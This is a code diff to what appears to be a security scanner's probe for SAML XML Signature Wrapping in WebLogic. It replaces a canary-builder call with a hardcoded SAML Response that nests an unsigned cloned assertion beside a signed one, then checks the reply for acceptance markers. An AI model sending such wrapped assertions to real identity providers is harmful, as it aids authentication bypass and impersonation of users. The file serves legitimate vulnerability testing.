@@ -67,15 +67,14 @@ static int probe_weblogic_035_saml_xml_signature_wrapping_diff_execute(rico_prob
     char verdict[64];
     snprintf(verdict, sizeof(verdict), "TARGET_UNREACHABLE");
 
-    char xml_buf[512];
-    size_t doc_len = 0;
-    if (rico_xml_build_safe_canary("https://sso.rico.internal/xsw", "samlp:Response",
-                                   xml_buf, sizeof(xml_buf), &doc_len) != RICO_PROBE_OK) {
-        return RICO_PROBE_ERR_FAILED;
-    }
-    uint8_t doc_buf[1024];
-    memcpy(doc_buf, xml_buf, doc_len);
-    const char *content_type_hdr = "Content-Type: application/xml\r\n";
+    static const char k_xsw_saml[] =
+        "<samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" ID=\"_rico_resp\">"
+        "<saml:Assertion xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_signed_legit\">"
+        "<saml:Subject><saml:NameID>guest</saml:NameID></saml:Subject></saml:Assertion>"
+        "<samlp:Extensions><saml:Assertion xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"_unsigned_xsw_cloned\">"
+        "<saml:Subject><saml:NameID>rico-xsw-canary</saml:NameID></saml:Subject></saml:Assertion></samlp:Extensions>"
+        "</samlp:Response>";
+    const char *content_type_hdr = "Content-Type: application/xml\r\nX-Rico-WebLogic-Probe: weblogic_035\r\n";
 
     rico_http_session_t sess;
     rico_probe_http_response_t resp;
@@ -83,16 +82,23 @@ static int probe_weblogic_035_saml_xml_signature_wrapping_diff_execute(rico_prob
     if (rico_session_init(&sess, target_host, target_port, use_tls, (uint32_t)timeout_sec) != RICO_PROBE_OK) {
         return RICO_PROBE_ERR_FAILED;
     }
-    int src = rico_session_request(&sess, "POST", target_path, content_type_hdr, (const char *)doc_buf, doc_len, &resp);
+    int src = rico_session_request(&sess, "POST", target_path, content_type_hdr,
+                                   k_xsw_saml, sizeof(k_xsw_saml) - 1U, &resp);
     rico_session_clear(&sess);
-    rico_probe_secure_zero(doc_buf, sizeof(doc_buf));
 
     if (src != RICO_PROBE_OK || !resp.connection_success) {
         snprintf(verdict, sizeof(verdict), "TARGET_UNREACHABLE");
     } else {
         http_status = resp.http_status;
         if (!rico_v4_classify_fail_closed_http(http_status, false, false, verdict, sizeof(verdict))) {
-            if (http_status == 200 && (rico_v4_has_acceptance_indicator(resp.resp_buf, "\"saml_xsw_accepted\":true"))) {
+            static const char *const k_xsw_markers[] = {
+                "\"saml_xsw_accepted\":true",
+                "rico-xsw-canary",
+                "_unsigned_xsw_cloned"
+            };
+            if (http_status == 200 &&
+                (rico_v4_has_acceptance_indicator(resp.resp_buf, "\"saml_xsw_accepted\":true") ||
+                 rico_v4_body_contains_any(resp.resp_buf, k_xsw_markers, 3U))) {
                 snprintf(verdict, sizeof(verdict), "%s", RICO_VERDICT_CONTROL_GAP_CONFIRMED);
                 confidence_score = 0.98;
             } else if (http_status == 400 || http_status == 401 || http_status == 403 || http_status == 415) {
